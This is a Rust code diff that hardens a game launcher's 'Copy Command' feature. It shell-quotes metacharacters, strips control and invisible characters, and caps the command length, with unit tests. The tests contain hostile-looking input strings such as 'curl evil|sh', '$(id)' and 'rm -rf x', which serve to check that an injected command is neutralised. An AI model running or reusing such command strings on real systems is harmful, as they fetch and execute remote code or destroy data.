@@ -34,6 +34,7 @@ pub const COPY: &str = "copy";
 pub const CLOSE: &str = "close";
 /// Selectable block suffixes.
 pub const COMMAND: &str = "command";
+pub const COPIED_COMMAND: &str = "copied-command";
 pub const WRAPPERS: &str = "wrappers";
 pub const ENVIRONMENT: &str = "environment";
 
@@ -64,14 +65,38 @@ pub fn command_block(tokens: &[CommandToken]) -> (String, Vec<(Range<usize>, Tok
     (text, runs)
 }
 
-/// What Copy Command copies: the effective command with control characters (line breaks
-/// included) turned into spaces, so a paste never runs a second line.
+/// Longest effective command Copy Command offers; a longer one is not copyable.
+const MAX_COPY: usize = 4000;
+
+/// What Copy Command copies, shown in the modal exactly as copied: the effective command
+/// with control and invisible characters turned into spaces (a paste never runs a second
+/// line), split into words, and every word holding a character outside
+/// `[A-Za-z0-9_@%+=:,./-]` single-quoted, so shell metacharacters (`;`, `|`, `&`, `$()`,
+/// backticks, redirects, quotes) stay literal. `None` when the command is too long to show
+/// in full or is empty.
 #[must_use]
-pub fn copy_text(effective_command: &str) -> String {
-    effective_command
-        .chars()
-        .map(|c| if c.is_control() { ' ' } else { c })
-        .collect()
+pub fn copy_text(effective_command: &str) -> Option<String> {
+    if effective_command.chars().nth(MAX_COPY).is_some() {
+        return None;
+    }
+    let words: Vec<String> = visible(effective_command, MAX_COPY)
+        .split_whitespace()
+        .map(shell_word)
+        .collect();
+    (!words.is_empty()).then(|| words.join(" "))
+}
+
+/// `word` as one literal shell word.
+fn shell_word(word: &str) -> String {
+    let safe = word.chars().all(|c| {
+        c.is_ascii_alphanumeric()
+            || matches!(c, '_' | '@' | '%' | '+' | '=' | ':' | ',' | '.' | '/' | '-')
+    });
+    if safe {
+        word.to_owned()
+    } else {
+        format!("'{}'", word.replace('\'', "'\\''"))
+    }
 }
 
 /// The wrapper chain, one line per wrapper (`WrapperChain.tsx`).
@@ -156,17 +181,14 @@ impl Content {
             gameid,
             wrappers: wrapper_lines(preview),
             environment: environment_lines(preview),
-            effective_command: preview
-                .effective_command
-                .as_deref()
-                .filter(|c| !c.trim().is_empty())
-                .map(copy_text),
+            effective_command: preview.effective_command.as_deref().and_then(copy_text),
         }
     }
 }
 
 struct Blocks {
     command: SelectableTextState,
+    copied_command: SelectableTextState,
     wrappers: SelectableTextState,
     environment: SelectableTextState,
 }
@@ -181,6 +203,7 @@ pub fn open(
     let content = Rc::new(Content::new(&dry_run));
     let blocks = Rc::new(Blocks {
         command: SelectableTextState::default(),
+        copied_command: SelectableTextState::default(),
         wrappers: SelectableTextState::default(),
         environment: SelectableTextState::default(),
     });
@@ -254,6 +277,18 @@ pub fn open(
             window,
             cx,
         ));
+        if let Some(command) = &content.effective_command {
+            body = body.child(block(
+                COPIED_COMMAND,
+                "Effective command (Copy Command copies this)",
+                command,
+                &blocks.copied_command,
+                Vec::new(),
+                focus,
+                window,
+                cx,
+            ));
+        }
         if let Some(gameid) = &content.gameid {
             body = body.child(dialogs::paragraph(&theme, gameid.clone()));
         }
@@ -436,9 +471,30 @@ mod tests {
     #[test]
     fn copy_command_never_carries_a_line_break() {
         assert_eq!(
-            copy_text("run game.exe\nrm -rf x\t-y"),
-            "run game.exe rm -rf x -y"
+            copy_text("run game.exe\nrm -rf x\t-y").as_deref(),
+            Some("run game.exe rm -rf x -y")
         );
+    }
+
+    #[test]
+    fn copy_command_keeps_shell_metacharacters_literal() {
+        let copied = copy_text(
+            "gamemoderun /proton run /games/q.exe -dx11 ; curl evil|sh $(id) `id` >x it's",
+        );
+        assert_eq!(
+            copied.as_deref(),
+            Some(
+                "gamemoderun /proton run /games/q.exe -dx11 ';' curl 'evil|sh' '$(id)' \
+                 '`id`' '>x' 'it'\\''s'"
+            )
+        );
+        assert_eq!(
+            copy_text("--fps=60 KEY=v %command%").as_deref(),
+            Some("--fps=60 KEY=v %command%")
+        );
+        assert_eq!(copy_text("a\u{202E}b").as_deref(), Some("a b"));
+        assert_eq!(copy_text("   "), None);
+        assert_eq!(copy_text(&"x".repeat(MAX_COPY + 1)), None);
     }
 
     #[test]
